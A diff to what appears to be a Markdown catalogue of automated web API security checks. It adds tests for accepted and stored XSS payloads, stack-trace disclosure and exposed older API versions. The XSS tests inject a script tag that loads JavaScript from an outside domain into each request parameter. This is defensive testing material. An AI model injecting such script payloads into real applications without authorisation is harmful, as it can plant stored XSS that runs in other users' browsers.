@@ -151,4 +151,76 @@ Perform the following steps:
 
 ## What to look for
 
-If the response to the modified request contains an HTTP response header `Allow` with a list of HTTP methods (example: `Allow: GET, HEAD, OPTIONS`) and the response to the baseline request does not contain it, then raise a finding indicating that the endpoint supports a hidden request parameter or header allowing to override the HTTP method.
+If the response to the modified request contains an HTTP response header `Allow` with a list of HTTP methods (example: `Allow: GET, HEAD, OPTIONS`) and the response to the baseline request does not contain it, then raise a finding indicating that the service supports a hidden request parameter or header allowing to override the HTTP method.
+
+# Detect acceptance of an XSS payload
+
+## Baseline severity
+
+Low
+
+## Authentication mode
+
+Authenticated
+
+## What to do
+
+For each parameter of the baseline request, send a request in which you replace the current parameter value by `<script src='//righettod.eu/js-remote-load-test.js'></script>`.
+
+## What to look for
+
+If the response status code to the modified request is from 200 to 299 then raise a finding with the parameter name because an XSS payload is accepted. A response echoing the payload is not required: the payload can be stored without being returned.
+
+# Detect storage of an XSS payload (follow-up of 'Detect acceptance of an XSS payload')
+
+## Baseline severity
+
+Medium
+
+## Authentication mode
+
+Authenticated
+
+## What to do
+
+Send the baseline request. The XSS payload may have been stored by an earlier assessment, so the request itself does not contain it.
+
+## What to look for
+
+If the response contains `<script src='//righettod.eu/js-remote-load-test.js'></script>` (or an escaped variant such as `<script src='\/\/righettod.eu\/js-remote-load-test.js'>` or `\u003cscript src=...`) then raise a finding because there is a potential XSS vulnerability of type stored.
+
+# Detect technical information disclosure via the return of a stack trace
+
+## Baseline severity
+
+Low
+
+## Authentication mode
+
+Authenticated
+
+## What to do
+
+Send the baseline request with a malformed body: if the body is JSON, remove its closing `}`; if the request has no body, replace the value of each numeric parameter with the string `invalid` (to cause a type conversion error) and the value of each non-numeric parameter with a 1000-character string of `A`.
+
+## What to look for
+
+If the response to the modified request contains a stack trace (examples: `Traceback (most recent call last)`, `at com.example.Class.method(File.java:12)`, `Caused by:`, `Exception in thread`, `System.NullReferenceException`, source file paths with line numbers) and the baseline response does not, then raise a finding. A generic error message without code-level details is not a finding.
+
+# Detect other version of the service exposed
+
+## Baseline severity
+
+Info
+
+## Authentication mode
+
+Authenticated
+
+## What to do
+
+If the URL contains a version identifier (examples: `/api/v1/`, `/api/service?version=1`) or an HTTP request header contains one (examples: `x-api-version: 1`, `api-version: 1.0.0`), then identify the major version number `N`. Ignore date-based versions. For each number from 1 to `N+2`, except `N`, send the baseline request with the version replaced by that number.
+
+## What to look for
+
+If the response to a modified request has an HTTP status code between 200 and 299, is not a generic error, and differs from the baseline response (so the server did not just ignore the unknown version and serve the default), then raise a finding with the version value that was accepted.
